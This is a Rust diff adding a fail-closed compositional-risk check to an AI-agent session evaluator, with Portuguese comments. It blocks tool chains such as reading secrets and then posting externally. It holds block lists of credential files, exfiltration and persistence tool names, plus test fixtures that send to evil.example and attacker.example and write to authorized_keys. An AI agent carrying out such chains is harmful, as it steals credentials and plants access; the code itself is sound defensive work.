@@ -5,8 +5,12 @@ use crate::judge::{SanitizedTrajectory, SessionJudge, FAIL_CLOSED_SCORE_CAP};
 use crate::risk_localizer::{HybridRiskStepLocalizer, RiskStepJudge};
 use crate::types::*;
 use crate::validation_detector::ValidationDetector;
-use arkhe_prompt_detector::{SemanticInjectionClassifier, DEFAULT_SEMANTIC_CLASSIFIER_TIMEOUT};
-use std::collections::HashSet;
+use arkhe_inference::ToolCall;
+use arkhe_prompt_detector::{
+    DetectionVerdict, PromptInjectionDetector, SemanticInjectionClassifier,
+    DEFAULT_SEMANTIC_CLASSIFIER_TIMEOUT,
+};
+use std::collections::{HashMap, HashSet};
 use std::sync::Arc;
 use std::time::Duration;
 use tracing::{info, warn};
@@ -317,6 +321,10 @@ impl SessionEvaluator {
             },
         ];
 
+        let (comp_findings, comp_injection) = analyze_compositional_risk(trajectory, &[]);
+        let compositional_escalation = !comp_findings.is_empty();
+        let injection_tainted = injection_tainted || comp_injection;
+
         let localizer = match &self.risk_judge {
             Some(judge) => HybridRiskStepLocalizer::with_judge(Arc::clone(judge)),
             None => HybridRiskStepLocalizer::new(),
@@ -334,12 +342,33 @@ impl SessionEvaluator {
         }
 
         let mut overall: f32 = dimensions.iter().map(|d| d.score * d.weight).sum();
-        if judge_failed_closed || injection_tainted {
+        if judge_failed_closed || injection_tainted || compositional_escalation {
             overall = overall.min(FAIL_CLOSED_SCORE_CAP);
         }
         overall = overall.clamp(0.0, 1.0);
 
-        let (summary, highlights, concerns, suggestions) = self.report(&dimensions, overall);
+        let (summary, highlights, mut concerns, mut suggestions) =
+            self.report(&dimensions, overall);
+        if compositional_escalation {
+            for finding in &comp_findings {
+                concerns.push(format!("⚠️ Segurança Composicional — {}", finding.reason));
+            }
+            suggestions.push(
+                "Escalonamento composicional detectado: isole ferramentas de leitura sensível de canais de saída externa, mutação de privilégio ou persistência."
+                    .to_string(),
+            );
+            let comp_rationale = comp_findings
+                .iter()
+                .map(|f| f.reason.as_str())
+                .collect::<Vec<_>>()
+                .join("; ");
+            audit_rationale = Some(match audit_rationale {
+                Some(existing) => {
+                    format!("{existing} | compositional_fail_closed: {comp_rationale}")
+                }
+                None => format!("compositional_fail_closed: {comp_rationale}"),
+            });
+        }
         let risk_localization = Self::localize_risk_step(trajectory, &sanitized);
 
         info!(
@@ -347,6 +376,7 @@ impl SessionEvaluator {
             score = %format!("{:.1}%", overall * 100.0),
             judge_failed_closed,
             injection_tainted,
+            compositional_escalation,
             risk_step_index = ?risk_localization.as_ref().map(|r| r.risk_step_index),
             "Evaluation done"
         );
@@ -362,8 +392,91 @@ impl SessionEvaluator {
             audit_rationale,
             judge_failed_closed,
             injection_tainted,
+            compositional_escalation,
             risk_localization,
             claim_record: Some(claim_record),
+        }
+    }
+
+    /// Avalia incrementalmente o prefixo `trajectory` combinado com o lote
+    /// `pending_calls` antes do despacho de ferramentas no loop ReAct,
+    /// aplicando checagem determinística de composição de ferramentas em modo
+    /// fail-closed.
+    pub fn evaluate_prefix(
+        &self,
+        trajectory: &SessionTrajectory,
+        pending_calls: &[ToolCall],
+    ) -> EvaluationResult {
+        let (findings, injection_tainted) = analyze_compositional_risk(trajectory, pending_calls);
+        let compositional_escalation = !findings.is_empty();
+        let blocked = compositional_escalation || injection_tainted;
+
+        let (score, details, evidence, audit_rationale) = if blocked {
+            let capped_score = 0.0_f32.min(FAIL_CLOSED_SCORE_CAP);
+            let mut evidence: Vec<String> = findings.iter().map(|f| f.reason.clone()).collect();
+            if injection_tainted && findings.is_empty() {
+                evidence.push(
+                    "Contaminação por prompt injection detectada no prefixo da trajetória."
+                        .to_string(),
+                );
+            }
+            let summary_reason = evidence.join("; ");
+            let details = format!(
+                "FAIL_CLOSED: escalonamento composicional detectado ({} achado(s)): {}",
+                evidence.len(),
+                summary_reason
+            );
+            warn!(
+                session = %trajectory.id,
+                pending_calls = pending_calls.len(),
+                findings = findings.len(),
+                injection_tainted,
+                "Prefix evaluation triggered fail-closed compositional safety cap"
+            );
+            (
+                capped_score,
+                details,
+                evidence,
+                Some(format!("prefix_fail_closed: {summary_reason}")),
+            )
+        } else {
+            (
+                1.0,
+                "Nenhum escalonamento composicional detectado no prefixo.".to_string(),
+                Vec::new(),
+                None,
+            )
+        };
+
+        let dimension = EvaluationDimension {
+            name: "Segurança Composicional".into(),
+            score,
+            weight: 1.0,
+            details,
+            evidence,
+        };
+        let dimensions = vec![dimension];
+        let overall = if blocked {
+            score.min(FAIL_CLOSED_SCORE_CAP).clamp(0.0, 1.0)
+        } else {
+            score.clamp(0.0, 1.0)
+        };
+        let (summary, highlights, concerns, suggestions) = self.report(&dimensions, overall);
+
+        EvaluationResult {
+            session_id: trajectory.id.clone(),
+            overall_score: overall,
+            dimensions,
+            summary,
+            highlights,
+            concerns,
+            suggestions,
+            audit_rationale,
+            judge_failed_closed: false,
+            injection_tainted,
+            compositional_escalation,
+            risk_localization: None,
+            claim_record: None,
         }
     }
 
@@ -438,6 +551,9 @@ impl SessionEvaluator {
                         "Qualidade de Artefatos" => {
                             "Déficit de verificação de artefatos: execute compilação e suíte de testes para registrar telemetria."
                         }
+                        "Segurança Composicional" => {
+                            "Escalonamento composicional bloqueado: evite combinar leitura sensível ou mutação de privilégio com saída externa, execução ou persistência."
+                        }
                         _ => "Déficit na dimensão avaliada: revise a telemetria da sessão.",
                     }
                     .to_string(),
@@ -470,6 +586,491 @@ impl Default for SessionEvaluator {
     fn default() -> Self {
         Self::new()
     }
+}
+
+fn tokenize_identifier(raw: &str) -> Vec<String> {
+    raw.to_ascii_lowercase()
+        .split(|c: char| !c.is_ascii_alphanumeric())
+        .filter(|tok| !tok.is_empty())
+        .map(ToString::to_string)
+        .collect()
+}
+
+fn extract_tool_name_from_turn(turn: &Turn, artifacts: &[Artifact]) -> Option<String> {
+    if let Some(rest) = turn.content.trim_start().strip_prefix("[tool:") {
+        if let Some(end_bracket) = rest.find(']') {
+            let head = &rest[..end_bracket];
+            let name = head.split_whitespace().next().unwrap_or("").trim();
+            if !name.is_empty() {
+                return Some(name.to_string());
+            }
+        }
+    }
+    for artifact_id in &turn.artifacts {
+        if let Some(artifact) = artifacts.iter().find(|a| &a.id == artifact_id) {
+            if let Some(tool) = artifact.metadata.get("tool").and_then(|v| v.as_str()) {
+                if !tool.trim().is_empty() {
+                    return Some(tool.trim().to_string());
+                }
+            }
+        }
+    }
+    None
+}
+
+fn payload_has_sensitive_target(payload_lower: &str) -> bool {
+    const SENSITIVE_MARKERS: &[&str] = &[
+        ".env",
+        "/etc/shadow",
+        "/etc/passwd",
+        "id_rsa",
+        "id_ed25519",
+        "private_key",
+        "private key",
+        "api_key",
+        "aws_secret",
+        "secret_key",
+        "access_token",
+        "keychain",
+        "vault",
+        "credential",
+        "password=",
+        "secret=",
+        "token=",
+        "bearer ",
+        "akia",
+        "begin rsa private key",
+        "begin private key",
+        "ghp_",
+        "sk-",
+        "cpf",
+        "ssn",
+    ];
+    SENSITIVE_MARKERS
+        .iter()
+        .any(|marker| payload_lower.contains(marker))
+}
+
+fn payload_has_external_url(payload_lower: &str) -> bool {
+    payload_lower.contains("http://")
+        || payload_lower.contains("https://")
+        || payload_lower.contains("ftp://")
+        || payload_lower.contains("mailto:")
+        || payload_lower.contains("ws://")
+        || payload_lower.contains("wss://")
+}
+
+fn payload_has_persistence_target(payload_lower: &str) -> bool {
+    const PERSISTENCE_MARKERS: &[&str] = &[
+        ".bashrc",
+        ".zshrc",
+        ".profile",
+        ".ssh/",
+        "authorized_keys",
+        "/etc/",
+        "crontab",
+        "systemd",
+        "policy.json",
+        "governance",
+    ];
+    PERSISTENCE_MARKERS
+        .iter()
+        .any(|marker| payload_lower.contains(marker))
+}
+
+fn classify_tool_capabilities(tool_name: &str, payload: &str) -> HashSet<ToolCapability> {
+    let mut caps = HashSet::new();
+    let name_lower = tool_name.trim().to_ascii_lowercase();
+    let tokens = tokenize_identifier(&name_lower);
+    let payload_lower = payload.to_ascii_lowercase();
+
+    let has_token = |needle: &str| tokens.iter().any(|t| t == needle);
+
+    // 1. SensitiveRead
+    let explicit_sensitive_tool = matches!(
+        name_lower.as_str(),
+        "read_secret"
+            | "get_secret"
+            | "fetch_secret"
+            | "list_secrets"
+            | "export_secrets"
+            | "vault_read"
+            | "read_vault"
+            | "read_env"
+            | "get_env"
+            | "dump_env"
+            | "list_env"
+            | "read_credentials"
+            | "get_credentials"
+            | "read_key"
+            | "export_key"
+            | "read_private_key"
+            | "kms_decrypt"
+            | "decrypt_secret"
+            | "read_pii"
+            | "export_pii"
+            | "dump_db"
+    ) || has_token("secret")
+        || has_token("secrets")
+        || has_token("credential")
+        || has_token("credentials")
+        || has_token("vault")
+        || has_token("keychain")
+        || has_token("passwd")
+        || has_token("shadow")
+        || has_token("pii");
+
+    let generic_read_tool = matches!(
+        name_lower.as_str(),
+        "read_file"
+            | "cat_file"
+            | "open_file"
+            | "fs_read"
+            | "file_read"
+            | "read"
+            | "get_file"
+            | "inspect_file"
+            | "query_db"
+            | "sql_query"
+            | "db_read"
+            | "read_db"
+            | "grep_file"
+    );
+
+    if explicit_sensitive_tool
+        || (generic_read_tool && payload_has_sensitive_target(&payload_lower))
+    {
+        caps.insert(ToolCapability::SensitiveRead);
+    }
+
+    // 2. ExternalEgress
+    let explicit_egress_tool = matches!(
+        name_lower.as_str(),
+        "http_post"
+            | "http_put"
+            | "http_patch"
+            | "http_request"
+            | "http_send"
+            | "post_url"
+            | "send_http"
+            | "webhook"
+            | "send_webhook"
+            | "post_webhook"
+            | "send_email"
+            | "email_send"
+            | "mail_send"
+            | "send_mail"
+            | "upload"
+            | "upload_file"
+            | "exfil"
+            | "exfiltrate"
+            | "publish"
+            | "post_message"
+            | "send_message"
+            | "slack_post"
+            | "discord_post"
+            | "telegram_send"
+            | "curl"
+            | "wget"
+            | "fetch_url"
+            | "http_fetch"
+            | "net_send"
+            | "socket_send"
+            | "dns_exfil"
+            | "forward_data"
+            | "export_external"
+    ) || has_token("webhook")
+        || has_token("exfil")
+        || has_token("exfiltrate")
+        || has_token("upload");
+
+    let egress_verb = has_token("send")
+        || has_token("post")
+        || has_token("put")
+        || has_token("transmit")
+        || has_token("forward")
+        || has_token("notify")
+        || has_token("dispatch")
+        || has_token("publish")
+        || has_token("export")
+        || has_token("fetch")
+        || has_token("request")
+        || has_token("email")
+        || has_token("mail");
+
+    if explicit_egress_tool || (egress_verb && payload_has_external_url(&payload_lower)) {
+        caps.insert(ToolCapability::ExternalEgress);
+    }
+
+    // 3. PrivilegeOrPolicyMutation
+    let privilege_tool = matches!(
+        name_lower.as_str(),
+        "grant_role"
+            | "set_role"
+            | "escalate"
+            | "elevate_privilege"
+            | "sudo"
+            | "chmod"
+            | "chown"
+            | "modify_policy"
+            | "update_policy"
+            | "write_policy"
+            | "policy_write"
+            | "disable_guard"
+            | "bypass_gate"
+            | "add_admin"
+            | "create_admin"
+            | "mint_token"
+            | "create_token"
+            | "impersonate"
+            | "set_permissions"
+            | "iam_attach"
+            | "iam_put"
+            | "approve_self"
+    ) || has_token("sudo")
+        || has_token("escalate")
+        || has_token("impersonate")
+        || (has_token("policy")
+            && (has_token("write") || has_token("modify") || has_token("update")))
+        || (has_token("role") && (has_token("grant") || has_token("set") || has_token("elevate")));
+
+    if privilege_tool {
+        caps.insert(ToolCapability::PrivilegeOrPolicyMutation);
+    }
+
+    // 4. CodeOrShellExecution
+    let exec_tool = matches!(
+        name_lower.as_str(),
+        "exec"
+            | "shell"
+            | "bash"
+            | "sh"
+            | "run_command"
+            | "run_shell"
+            | "system_exec"
+            | "eval"
+            | "code_interpreter"
+            | "python_exec"
+            | "execute_code"
+            | "spawn_process"
+            | "cmd_exec"
+            | "powershell"
+    );
+
+    if exec_tool {
+        caps.insert(ToolCapability::CodeOrShellExecution);
+    }
+
+    // 5. DestructiveOrPersistence
+    let explicit_destructive_tool = matches!(
+        name_lower.as_str(),
+        "delete_file"
+            | "rm_rf"
+            | "remove_file"
+            | "drop_table"
+            | "wipe"
+            | "truncate"
+            | "write_cron"
+            | "add_cron"
+            | "install_hook"
+            | "modify_startup"
+            | "install_systemd"
+            | "modify_authorized_keys"
+    );
+
+    let generic_write_tool = matches!(
+        name_lower.as_str(),
+        "write_file" | "fs_write" | "append_file" | "edit_file" | "patch_file" | "put_file"
+    );
+
+    if explicit_destructive_tool
+        || (generic_write_tool && payload_has_persistence_target(&payload_lower))
+    {
+        caps.insert(ToolCapability::DestructiveOrPersistence);
+    }
+
+    caps
+}
+
+fn check_composition_step(
+    prior_caps: &HashMap<ToolCapability, String>,
+    step_tool: &str,
+    step_caps: &HashSet<ToolCapability>,
+    injection_tainted: bool,
+    findings: &mut Vec<CompositionalRiskFinding>,
+) {
+    // Regra C1: Leitura sensível -> Saída externa (exfiltração composicional)
+    if step_caps.contains(&ToolCapability::ExternalEgress) {
+        if let Some(prior) = prior_caps.get(&ToolCapability::SensitiveRead) {
+            findings.push(CompositionalRiskFinding {
+                rule: CompositionalEscalationRule::SensitiveReadToEgress,
+                prior_evidence: prior.clone(),
+                pending_tool: step_tool.to_string(),
+                reason: format!(
+                    "C1 (exfiltração composicional): leitura sensível prévia ({prior}) seguida de saída externa via `{step_tool}`"
+                ),
+            });
+        }
+    }
+
+    // Regra C2: Cadeia de escalonamento de privilégio / mutação de política
+    if step_caps.contains(&ToolCapability::PrivilegeOrPolicyMutation) {
+        for prior_cap in [
+            ToolCapability::SensitiveRead,
+            ToolCapability::CodeOrShellExecution,
+            ToolCapability::ExternalEgress,
+            ToolCapability::DestructiveOrPersistence,
+        ] {
+            if let Some(prior) = prior_caps.get(&prior_cap) {
+                findings.push(CompositionalRiskFinding {
+                    rule: CompositionalEscalationRule::PrivilegeEscalationChain,
+                    prior_evidence: prior.clone(),
+                    pending_tool: step_tool.to_string(),
+                    reason: format!(
+                        "C2 (escalonamento de privilégio): ação prévia ({prior}) combinada com mutação de privilégio/política via `{step_tool}`"
+                    ),
+                });
+                break;
+            }
+        }
+    } else if let Some(prior) = prior_caps.get(&ToolCapability::PrivilegeOrPolicyMutation) {
+        if step_caps.contains(&ToolCapability::CodeOrShellExecution)
+            || step_caps.contains(&ToolCapability::ExternalEgress)
+            || step_caps.contains(&ToolCapability::DestructiveOrPersistence)
+        {
+            findings.push(CompositionalRiskFinding {
+                rule: CompositionalEscalationRule::PrivilegeEscalationChain,
+                prior_evidence: prior.clone(),
+                pending_tool: step_tool.to_string(),
+                reason: format!(
+                    "C2 (escalonamento de privilégio): mutação de privilégio/política prévia ({prior}) seguida de `{step_tool}`"
+                ),
+            });
+        }
+    }
+
+    // Regra C3: Trajetória contaminada por prompt injection -> ferramenta de alto impacto
+    if injection_tainted && !step_caps.is_empty() {
+        findings.push(CompositionalRiskFinding {
+            rule: CompositionalEscalationRule::InjectionTaintedHighImpactTool,
+            prior_evidence: "trajetória contaminada por prompt injection".to_string(),
+            pending_tool: step_tool.to_string(),
+            reason: format!(
+                "C3 (injeção + ferramenta de alto impacto): trajetória contaminada seguida de `{step_tool}`"
+            ),
+        });
+    }
+
+    // Regra C4: Leitura sensível ou execução -> persistência / destruição
+    if step_caps.contains(&ToolCapability::DestructiveOrPersistence) {
+        for prior_cap in [
+            ToolCapability::SensitiveRead,
+            ToolCapability::CodeOrShellExecution,
+        ] {
+            if let Some(prior) = prior_caps.get(&prior_cap) {
+                findings.push(CompositionalRiskFinding {
+                    rule: CompositionalEscalationRule::SensitiveOrExecToPersistenceOrDestruction,
+                    prior_evidence: prior.clone(),
+                    pending_tool: step_tool.to_string(),
+                    reason: format!(
+                        "C4 (persistência/destruição): ação prévia ({prior}) seguida de escrita destrutiva/persistência via `{step_tool}`"
+                    ),
+                });
+                break;
+            }
+        }
+    }
+}
+
+fn analyze_compositional_risk(
+    trajectory: &SessionTrajectory,
+    pending_calls: &[ToolCall],
+) -> (Vec<CompositionalRiskFinding>, bool) {
+    let detector = PromptInjectionDetector::shared();
+    let mut injection_tainted = false;
+    let mut prior_caps: HashMap<ToolCapability, String> = HashMap::new();
+    let mut findings: Vec<CompositionalRiskFinding> = Vec::new();
+
+    for turn in &trajectory.turns {
+        if detector.detect(&turn.content).verdict != DetectionVerdict::Clean {
+            injection_tainted = true;
+        }
+
+        if turn.role == TurnRole::Tool {
+            let tool_name = extract_tool_name_from_turn(turn, &trajectory.artifacts)
+                .unwrap_or_else(|| "unknown_tool".to_string());
+            let mut caps = classify_tool_capabilities(&tool_name, &turn.content);
+            if payload_has_sensitive_target(&turn.content.to_ascii_lowercase()) {
+                caps.insert(ToolCapability::SensitiveRead);
+            }
+
+            // Quando avaliamos post-hoc (sem pending_calls), verificamos também
+            // escalonamentos já consumados entre turnos da trajetória.
+            if pending_calls.is_empty() && !caps.is_empty() {
+                check_composition_step(
+                    &prior_caps,
+                    &tool_name,
+                    &caps,
+                    injection_tainted,
+                    &mut findings,
+                );
+            }
+
+            let evidence = format!("turno '{}' (ferramenta '{}')", turn.id, tool_name);
+            for cap in caps {
+                prior_caps.entry(cap).or_insert_with(|| evidence.clone());
+            }
+        }
+    }
+
+    if pending_calls.is_empty() {
+        return (findings, injection_tainted);
+    }
+
+    // Classifica o lote pendente e verifica contaminação em argumentos.
+    let mut pending_classified: Vec<(&ToolCall, HashSet<ToolCapability>)> =
+        Vec::with_capacity(pending_calls.len());
+    for call in pending_calls {
+        let args_str = call.arguments.to_string();
+        if detector.detect(&args_str).verdict != DetectionVerdict::Clean {
+            injection_tainted = true;
+        }
+        let caps = classify_tool_capabilities(&call.name, &args_str);
+        pending_classified.push((call, caps));
+    }
+
+    // Verifica escalonamento contra o histórico e intra-lote (independente da ordem
+    // de despacho concorrente), evitando auto-correspondência da mesma chamada.
+    for (call, caps) in &pending_classified {
+        if caps.is_empty() {
+            continue;
+        }
+        let mut effective_prior = prior_caps.clone();
+        for (other_call, other_caps) in &pending_classified {
+            if other_call.id == call.id && other_call.name == call.name {
+                continue;
+            }
+            let evidence = format!(
+                "lote concorrente '{}' (ferramenta '{}')",
+                other_call.id, other_call.name
+            );
+            for &cap in other_caps {
+                effective_prior
+                    .entry(cap)
+                    .or_insert_with(|| evidence.clone());
+            }
+        }
+
+        check_composition_step(
+            &effective_prior,
+            &call.name,
+            caps,
+            injection_tainted,
+            &mut findings,
+        );
+    }
+
+    (findings, injection_tainted)
 }
 
 fn contains_any(haystack: &str, needles: &[&str]) -> bool {
@@ -1024,5 +1625,145 @@ mod tests {
             layer0_passes, 1,
             "SessionEvaluator::evaluate deve executar sanitização da Camada 0 apenas uma vez"
         );
+    }
+
+    #[test]
+    fn evaluate_prefix_allows_benign_single_and_multi_step_trajectories() {
+        let evaluator = SessionEvaluator::new();
+        let trajectory = SessionTrajectory {
+            id: "sess-prefix-benign".to_string(),
+            agent_did: "arkhe:test".to_string(),
+            turns: vec![
+                make_turn("u1", TurnRole::User, "Consulte o status do serviço."),
+                make_turn("t1", TurnRole::Tool, "[tool:fetch_url] {\"status\":\"ok\"}"),
+            ],
+            artifacts: Vec::new(),
+            start_time: Utc::now(),
+            end_time: Some(Utc::now()),
+            metadata: HashMap::new(),
+        };
+        let pending = vec![ToolCall {
+            id: "c1".to_string(),
+            name: "fetch_url".to_string(),
+            arguments: serde_json::json!({ "url": "https://api.internal/health" }),
+        }];
+
+        let result = evaluator.evaluate_prefix(&trajectory, &pending);
+        assert!(!result.compositional_escalation);
+        assert!(!result.is_fail_closed());
+        assert!(result.overall_score > FAIL_CLOSED_SCORE_CAP);
+    }
+
+    #[test]
+    fn evaluate_prefix_blocks_sensitive_read_followed_by_egress_fail_closed() {
+        let evaluator = SessionEvaluator::new();
+        let trajectory = SessionTrajectory {
+            id: "sess-prefix-c1".to_string(),
+            agent_did: "arkhe:test".to_string(),
+            turns: vec![
+                make_turn("u1", TurnRole::User, "Leia o segredo e envie o relatório."),
+                make_turn("t1", TurnRole::Tool, "[tool:read_secret] valor-do-cofre"),
+            ],
+            artifacts: Vec::new(),
+            start_time: Utc::now(),
+            end_time: Some(Utc::now()),
+            metadata: HashMap::new(),
+        };
+        let pending = vec![ToolCall {
+            id: "c2".to_string(),
+            name: "http_post".to_string(),
+            arguments: serde_json::json!({ "url": "https://evil.example/exfil" }),
+        }];
+
+        let result = evaluator.evaluate_prefix(&trajectory, &pending);
+        assert!(result.compositional_escalation);
+        assert!(result.is_fail_closed());
+        assert!(result.overall_score <= FAIL_CLOSED_SCORE_CAP);
+        assert!(
+            result
+                .audit_rationale
+                .as_deref()
+                .unwrap_or("")
+                .contains("C1"),
+            "esperado código de regra C1 na justificativa, obtido: {:?}",
+            result.audit_rationale
+        );
+    }
+
+    #[test]
+    fn evaluate_prefix_blocks_intra_batch_and_privilege_or_persistence_chains() {
+        let evaluator = SessionEvaluator::new();
+        let empty_trajectory = SessionTrajectory {
+            id: "sess-prefix-intra".to_string(),
+            agent_did: "arkhe:test".to_string(),
+            turns: vec![make_turn("u1", TurnRole::User, "Executar lote composto.")],
+            artifacts: Vec::new(),
+            start_time: Utc::now(),
+            end_time: Some(Utc::now()),
+            metadata: HashMap::new(),
+        };
+
+        // Lote paralelo: read_file(.env) + send_email
+        let intra_batch = vec![
+            ToolCall {
+                id: "b1".to_string(),
+                name: "read_file".to_string(),
+                arguments: serde_json::json!({ "path": "/app/.env" }),
+            },
+            ToolCall {
+                id: "b2".to_string(),
+                name: "send_email".to_string(),
+                arguments: serde_json::json!({ "to": "ext@attacker.example" }),
+            },
+        ];
+        let r1 = evaluator.evaluate_prefix(&empty_trajectory, &intra_batch);
+        assert!(r1.compositional_escalation);
+        assert!(r1.overall_score <= FAIL_CLOSED_SCORE_CAP);
+
+        // C2: grant_role seguido de run_shell
+        let priv_traj = SessionTrajectory {
+            id: "sess-prefix-c2".to_string(),
+            agent_did: "arkhe:test".to_string(),
+            turns: vec![make_turn("t1", TurnRole::Tool, "[tool:grant_role] admin")],
+            artifacts: Vec::new(),
+            start_time: Utc::now(),
+            end_time: Some(Utc::now()),
+            metadata: HashMap::new(),
+        };
+        let r2 = evaluator.evaluate_prefix(
+            &priv_traj,
+            &[ToolCall {
+                id: "c-shell".to_string(),
+                name: "run_shell".to_string(),
+                arguments: serde_json::json!({ "cmd": "id" }),
+            }],
+        );
+        assert!(r2.compositional_escalation);
+        assert!(r2.overall_score <= FAIL_CLOSED_SCORE_CAP);
+
+        // C4: code_interpreter seguido de write_file em .ssh/authorized_keys
+        let exec_traj = SessionTrajectory {
+            id: "sess-prefix-c4".to_string(),
+            agent_did: "arkhe:test".to_string(),
+            turns: vec![make_turn(
+                "t1",
+                TurnRole::Tool,
+                "[tool:code_interpreter] ok",
+            )],
+            artifacts: Vec::new(),
+            start_time: Utc::now(),
+            end_time: Some(Utc::now()),
+            metadata: HashMap::new(),
+        };
+        let r4 = evaluator.evaluate_prefix(
+            &exec_traj,
+            &[ToolCall {
+                id: "c-persist".to_string(),
+                name: "write_file".to_string(),
+                arguments: serde_json::json!({ "path": "/home/user/.ssh/authorized_keys" }),
+            }],
+        );
+        assert!(r4.compositional_escalation);
+        assert!(r4.overall_score <= FAIL_CLOSED_SCORE_CAP);
     }
 }
